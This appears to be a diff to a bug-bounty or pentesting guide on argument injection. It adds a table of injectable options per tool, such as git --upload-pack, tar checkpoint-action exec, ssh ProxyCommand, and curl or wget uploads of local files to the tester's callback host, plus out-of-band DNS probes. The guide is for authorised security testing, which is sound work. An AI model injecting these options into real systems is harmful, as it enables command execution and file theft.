@@ -124,6 +124,30 @@ For each attacker-controlled argument, answer:
 
 For black-box testing, compare an ordinary operand with option-prefixed, delimiter-bearing, control-character, and platform-specific Unicode variants. Match tests to options that actually exist in the deployed binary/version.
 
+### Black-box options worth trying per tool
+
+Guess the tool from the feature (repo import → git, "fetch URL" → curl/wget,
+thumbnail → ImageMagick/ffmpeg, archive → tar/zip, PDF → wkhtmltopdf/ghostscript)
+and send an option where the operand goes:
+
+| Tool | Harmless proof first | Impactful option |
+|---|---|---|
+| git (`ref`, `branch`, `url`, `path`) | `--version` → output changes / error names git | `--upload-pack=<cmd>` (clone/ls-remote), `-c core.sshCommand=<cmd>`, `--output=<path>` (diff/log), `--exec=` |
+| curl | `-V`, `--help` | `-o /path` write, `-K <file>` config, `--proxy http://<id>.oast.fun`, `-F x=@/etc/hostname` upload to your host |
+| wget | `--version` | `--post-file=/etc/hostname` to your host, `-O <path>`, `--use-askpass=<cmd>` |
+| tar | `--version` | `--checkpoint=1 --checkpoint-action=exec=<cmd>`, `--to-command=<cmd>` |
+| zip / 7z | `-v` | zip `-TT=<cmd> -T` (test command) |
+| ssh / scp / rsync | `-V` | `-oProxyCommand=<cmd>` (ssh, scp), rsync `-e <cmd>` |
+| find | — | `-exec <cmd> ;`, `-fprintf <path>` |
+| ImageMagick / gm | `-version` | `-write <path>`, `@/etc/hostname` (reads a file as arguments) |
+| ffmpeg | `-version` | input `-i /etc/hostname` or a concat/HLS input reading local files |
+| sendmail / mail | — | `-X <logfile>` writes the message, `-C <file>` alternate config |
+
+Blind: put the interactsh host in a network option (`--proxy`, `-oProxyCommand=nslookup <id>.oast.fun`)
+— a DNS hit proves the option was parsed. Stop at the harmless proof plus one
+callback; file writes and command options are the escalation to describe, or
+to run once with a marker file in a temp directory only if the program allows RCE proof.
+
 ## Validation
 
 - Show the final `argv` or secondary parser input, not only the application log line.
@@ -164,7 +188,3 @@ For black-box testing, compare an ordinary operand with option-prefixed, delimit
 ## Triage reality
 
 - Option interpreted but harmless (`--version` output) = proof of injection, low until an impactful option is shown; file write/read or command execution via the tool's options = high/critical.
-
-## Summary
-
-Argument injection is control of a trusted program's behavior through its argv or a parser reached from argv. Preserve parser boundaries in the model: list-form execution, command-string tokenization, Windows runtime conversion, option parsing, and response/config-file parsing are distinct stages with distinct exploit conditions.
